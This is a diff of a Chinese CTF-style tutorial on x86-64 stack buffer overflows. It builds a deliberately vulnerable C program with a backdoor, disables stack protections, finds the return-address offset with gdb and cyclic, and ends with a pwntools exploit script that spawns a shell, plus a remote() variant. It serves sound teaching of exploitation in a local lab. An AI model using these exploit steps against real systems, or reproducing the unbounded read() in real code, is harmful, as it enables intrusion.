@@ -1,73 +1,200 @@
 栈溢出
 ========================================
 
-栈帧与返回地址
+本节导学
 ----------------------------------------
-- 调用约定：x86-64 下前六个整型参数依次走 ``rdi``、``rsi``、``rdx``、``rcx``、``r8``、``r9``，其余压栈
-- 函数入口执行 ``push rbp; mov rbp, rsp; sub rsp, N`` 建立栈帧，局部缓冲区位于 ``rbp-N``
-- 返回地址保存在 ``rbp+8``，``leave; ret`` 时从栈上弹出
-- 写入超过缓冲区长度就会覆盖保存的 ``rbp`` 与返回地址
-- 32 位环境参数走栈，偏移计算与 64 位不同，不能混用
+- 学完能做到：给一个带无边界拷贝的 C 程序，先在纸上画出栈帧，再用 ``cyclic`` 求出覆盖返回地址的精确偏移（OFFSET），最后用 pwntools 写出脚本拿到 shell。
+- 前置知识：x86-64 六个整型参数寄存器与调用约定（见 basic/code/asm）、函数序言与 ``leave; ret`` 的含义、C 语言里数组不检查边界的常识（见 basic/code/c）。
+- 真实工作中的位置：栈溢出是二进制漏洞的入门题，也是所有"内存破坏"思路的原型。搞懂一次真实发生的覆盖，后面格式化字符串、堆、ROP 都是它的变体。CTF 里它出现频率最高，真实设备固件里也常见。
 
-溢出点识别
+原理
 ----------------------------------------
-- 危险函数：``strcpy``、``strcat``、``sprintf``、``gets``、长度可控的 ``memcpy``、``read``
-- 手写循环拷贝缺少边界检查，栈上变长数组（VLA）长度未校验
-- 编译期信号：是否开启 ``-fstack-protector``，是否用 ``-z execstack`` 放开栈执行
-- 用 ``objdump -d`` 或反编译确认缓冲区大小，据此推断可控数据与返回地址的距离
+栈是用来存"函数这次调用"的现场：参数、返回地址、保存的 rbp、局部变量。函数被调用时，调用者用 ``call`` 把返回地址压栈，被调用者再用 ``push rbp; mov rbp, rsp; sub rsp, N`` 圈出自己的地盘。函数结束时 ``leave; ret`` 把现场拆掉，``ret`` 从栈上弹出返回地址交给 CPU。
 
-偏移计算
+类比：栈帧像一叠餐盘。最上面是最近的函数，你的局部变量就放在这层盘子上。往盘子上倒水没人在意；倒太多，水就顺着流到下面那层——而下面那层放着"吃完饭该回哪个工位"的便签。便签被浸湿，你就回不去了，去了水写的地方。
+
+因果链：
+1. C 语言的数组、``read``、``gets``、``strcpy`` 都不检查长度，写多少由输入决定。
+2. 局部缓冲区在栈上，位置固定在 ``rbp-0x40`` 一类偏移，返回地址就在它上方 ``rbp+8``。
+3. 只要输入长度超过缓冲区到返回地址的距离，返回地址就被输入的后半段覆盖。
+4. 函数执行到 ``ret`` 时把这个值弹进 ``rip``，执行流跳到我们写进去的地址。
+
+分类与判断
 ----------------------------------------
-用固定模式确定覆盖长度：
+按覆盖目标分（决定利用形态）：
+- 覆盖返回地址：最经典，能直接劫持控制流，判据是崩溃时 ``rip`` 等于你输入的一段字符。
+- 覆盖相邻局部变量：改掉一个判断用的标志位就能绕过校验，判据是输入长度不需要碰到返回地址就已经改变行为。
+- 覆盖函数指针：回调、虚表一类结构，判据是崩溃点的地址来自堆或全局区的数据段。
+
+按保护组合分（决定路线）：
+- 无 Canary、无 PIE：直接 ret2text 或 ret2plt，最简单。
+- 有 Canary：必须先泄露哨兵值并原样写回，判据是反汇编里出现 ``fs:0x28``。
+- 有 PIE：返回地址本身是随机的，需要先泄露一个代码地址，判据是 ``checksec`` 显示 ``PIE enabled``。
+
+按可控长度分：
+- 长度充足可以放下完整 ROP 链；长度刚好只够覆盖返回地址时只能跳一个地址，改用 one_gadget 或栈迁移。
+
+前置知识速查
+----------------------------------------
+1. 参数寄存器：``rdi``、``rsi``、``rdx``、``rcx``、``r8``、``r9``，第七个参数起走栈。调用 ``system`` 时参数必须先在 ``rdi`` 里。
+2. 函数序言与尾声：序言 ``push rbp; mov rbp, rsp; sub rsp, N``，尾声 ``leave``\ （等价 ``mov rsp, rbp; pop rbp``）加 ``ret``。
+3. 保护检查：``checksec --file=./vuln``，重点看 ``Canary``、``NX``、``PIE`` 三项。
+4. 打包函数：``p64(ADDRESS)`` 把地址变成 8 字节小端，``u64(data.ljust(8, b"\x00"))`` 反向解包。
+
+环境准备
+----------------------------------------
+写一个故意有洞的程序，存成 ``vuln.c``：
+
+::
+
+    #include <stdio.h>
+    #include <stdlib.h>
+    #include <unistd.h>
+
+    void backdoor(void) { system("/bin/sh"); }
+
+    int main(void) {
+        char buf[64];
+        write(1, "name: ", 6);
+        read(0, buf, 0x200);      /* 读 512 字节进 64 字节的缓冲区 */
+        return 0;
+    }
+
+编译并关掉两个会挡住演示的保护（本地实验专用）：
+
+::
+
+    gcc -fno-stack-protector -no-pie -o vuln vuln.c
+    checksec --file=./vuln
+
+应看到：``Arch: amd64-64-little``、``RELRO: Partial RELRO``、``Stack: No canary found``、``NX: NX enabled``、``PIE: No PIE``。
+判读：没有 Canary 意味着可以直接覆盖返回地址；没有 PIE 意味着 ``backdoor`` 的地址是固定值，可以直接写进 payload；NX 开着但这次我们只跳程序自己的函数，不受影响。
+
+分步实操
+----------------------------------------
+Step 1：画出栈帧，先看清目标在哪
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+用 gdb 在 ``read`` 之后下一断点，观察真实布局：
+
+::
+
+    gdb -q ./vuln
+    (gdb) b *main+60
+    (gdb) run
+    (gdb) p &buf
+    (gdb) p/x $rbp
+
+应看到的文字版布局（低地址在下，高地址在上）：
+
+::
+
+        高地址
+        +------------------+
+        | caller frame     |
+        +------------------+
+        | saved rbp        |  <- rbp+0    leave 时 pop 回 rbp
+        +------------------+
+        | return address   |  <- rbp+8    ret 时弹入 rip，改写目标
+        +------------------+
+        |   (padding)      |
+        | buf[64]          |  <- rbp-0x40 read 的写入起点
+        |   ...            |
+        +------------------+
+        低地址
+
+判读：``&buf`` 打印出类似 ``0x7fffffffe4a0``，``$rbp`` 是 ``0x7fffffffe4e0``，两者差 0x40，正好是 64 字节的缓冲区。返回地址在 ``rbp+8``，所以从 ``buf`` 起点到返回地址是 0x40 + 8 = 0x48 = 72 字节。这个 72 就是后面要用的 OFFSET。
+
+Step 2：制造崩溃并确认覆盖
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+先给一段明显过长的输入，看程序死在哪里：
+
+::
+
+    python3 -c "print('A'*100)" | ./vuln; echo $?
+
+应看到 ``Segmentation fault``，退出码 139。判读：没有任何报错信息、直接段错误，说明返回地址被执行了；但还没证明是"我们写的 A"导致的，下一步用模式串确认。
+
+Step 3：用 pattern 求精确偏移
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+``cyclic`` 生成的是"任意 4 字节组合只出现一次"的序列，所以崩溃时的 ``rip`` 能反查出位置：
 
 ::
 
     cyclic 200 > pattern.txt
     gdb -q ./vuln
     (gdb) run < pattern.txt
-    (gdb) cyclic -l 0x6161616c
+    (gdb) info registers rip
+    (gdb) cyclic -l 0x6161616c6161616b
 
-偏移确定后 payload 结构为：填充加新返回地址，再加后续参数或 ROP 链。
+应看到 ``rip`` 是一个像 ``0x6161616c6161616b`` 的怪地址（不是 0x41414141），执行 ``cyclic -l`` 后输出 ``72``。判读：``rip`` 是这类 ASCII 值说明返回地址被输入覆盖，偏移就是查到的数；若它是 ``0x0`` 或某个 libc 地址，说明崩溃发生在别处（常见于局部变量被写坏后提前触发），先看 ``bt``。
 
-利用思路
-----------------------------------------
-- ret2text：返回到程序内已有的后门函数或 ``system@plt``，需 PIE 关闭或已知基址
-- ret2shellcode：栈或可写段可执行时直接跳转 shellcode，需 NX 关闭
-- ret2libc：泄露 libc 中某函数的实际地址，算出基址后返回 ``system`` 与 ``/bin/sh``
-- ret2csu：缺少合适 gadget 时借用 ``__libc_csu_init`` 的片段设置寄存器
-- 栈迁移：可控空间不足时用 ``leave; ret`` 把栈搬到更大的缓冲区
+Step 4：找到要跳的目标地址
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+无 PIE 时 ``backdoor`` 的地址固定，直接从二进制里读：
 
-利用脚本骨架
-----------------------------------------
+::
+
+    objdump -d ./vuln | grep -A2 "<backdoor>:" ; nm ./vuln | grep backdoor
+
+应看到 ``0000000000401186 <backdoor>:`` 一类结果。判读：冒号前那串十六进制就是 p64 要填的值；若程序里没有现成的后门函数，就改跳到 ``system@plt``，此时还得把 ``/bin/sh`` 的地址放进 ``rdi``，那是下一节 ROP 的内容。
+
+Step 5：写出脚本，本地打通
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+把偏移和目标地址写成常量，脚本里保留注释说明来源：
 
 ::
 
     from pwn import *
-
     context(arch="amd64", os="linux", log_level="debug")
-    io = process("./vuln")                # 远程改为 remote("HOST", PORT)
+    elf = ELF("./vuln")
 
-    OFFSET = 0x48
-    pop_rdi = 0x4012a3
-    binsh = 0x402010
-    system_plt = 0x401050
+    OFFSET   = 0x48                      # cyclic -l 求得；= &buf 到 rbp+8 的距离
+    backdoor = elf.symbols["backdoor"]   # 无 PIE，符号值即运行时地址
 
-    payload = b"A" * OFFSET + p64(pop_rdi) + p64(binsh) + p64(system_plt)
-    io.sendlineafter(b"> ", payload)
+    io = process("./vuln")
+    payload = b"A" * OFFSET + p64(backdoor)
+    io.send(payload)
     io.interactive()
 
-走 ret2libc 时，先用 ``puts`` 或 ``write`` 泄露 ``got`` 表中的真实地址，按已知偏移算出 libc 基址，再分两次交互完成利用。
+应看到：程序打印 ``name: `` 后直接变成交互 shell，在 ``interactive()`` 里敲 ``id`` 能回显当前用户。
+
+Step 6：改成远程，验证环境一致性
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+把 ``process`` 换成 ``remote``，其余不动：
+
+::
+
+    io = remote("HOST", PORT)            # 本地调试时换回 process("./vuln")
+
+判读：本地通远程不通时，先核对二进制是否同一份（``md5sum``），再核对 libc 版本，最后才怀疑脚本。
+
+验证与判读
+----------------------------------------
+成功的最小证据链：崩溃时 ``rip`` 是输入里的字符 → ``cyclic -l`` 的偏移能被 ``p &buf`` 与 ``$rbp`` 的差值印证 → payload 长度为 OFFSET+8 时 ``rip`` 变成目标地址 → 拿到 shell 后 ``id`` 有回显。失败时先查三件事：偏移对不对（差 8 字节最常见，漏算了 saved rbp）、目标地址对不对（PIE 开着时每次都变）、栈有没有对齐（进 ``system`` 后崩在 ``movaps``）。
 
 常见坑
 ----------------------------------------
-- 栈对齐：x86-64 的 ``movaps`` 要求 16 字节对齐，调用 ``system`` 前多放一个 ``ret`` 即可
-- 坏字符：``0x0a``、``0x00`` 可能被输入函数截断，改用 ``send`` 而不是 ``sendline``
-- 保护未确认：PIE 开启需先泄露地址，Canary 存在需先泄露 canary
-- seccomp：沙箱只放开部分系统调用，``execve`` 不可用时改用 ``open``、``read``、``write`` 读 flag
-- libc 不匹配：本地与远程 libc 版本不同会导致偏移错误，用题目提供的 libc 校验
+- 栈对齐：x86-64 的 ``movaps`` 要求 16 字节对齐，调用 ``system`` 前若 ``rsp % 16 != 8``，链里多放一个 ``ret`` 即可修好。
+- 坏字符：``0x0a`` 会被 ``read`` 之后的逻辑或行缓冲截断，``0x00`` 会被 ``strcpy`` 截断，所以用 ``send`` 而不是 ``sendline``。
+- 把 PIE 当 ASLR：PIE 随机化的是可执行文件基址，ASLR 还随机化栈、堆与 libc；两者都开时必须先泄露。
+- 偏移方向算反：缓冲区在 ``rbp-0x40``，返回地址在 ``rbp+8``，中间还有 8 字节 saved rbp，少算它必崩。
+- libc 不匹配：本地 ``ldd`` 与远程版本不同，ret2libc 的偏移会差出几十 KB，用题目给的 libc 或 libc.rip 反查。
+
+练习
+----------------------------------------
+1. 把 ``read`` 换成 ``gets`` 重新求偏移，OFFSET 还是 72 吗？解释差异来源。
+2. 编译时加 ``-z execstack``，改成 ret2shellcode：把 shellcode 放在缓冲区开头，跳到栈上执行。
+3. 编译时去掉 ``-fno-stack-protector``，观察崩溃点变成 ``__stack_chk_fail``，说明 Canary 在何时生效。
+4. 删掉程序里的 ``backdoor``，改成"用 ``system@plt`` + 栈上写入的 ``/bin/sh``"完成利用（提示：需要 ``pop rdi; ret``，见下一节）。
+5. 组合题：在 payload 末尾接一个 ``write`` 泄露再返回 ``main``，为第二次利用铺路。
+
+小结
+----------------------------------------
+原理是"局部缓冲区与返回地址共享一段连续栈空间"，判据是"崩溃时 ``rip`` 由输入字符构成、``cyclic -l`` 能反查出偏移"，动作是"画栈帧 → 求 OFFSET → 填目标地址 → 本地通再改远程"。
 
 参考链接
 ----------------------------------------
-- `pwntools <https://github.com/Gallopsled/pwntools>`_
+- `pwntools 文档 <https://docs.pwntools.com/>`_
+- `pwndbg <https://github.com/pwndbg/pwndbg>`_
 - `ROP Emporium <https://ropemporium.com/>`_
 - `libc database <https://libc.rip/>`_
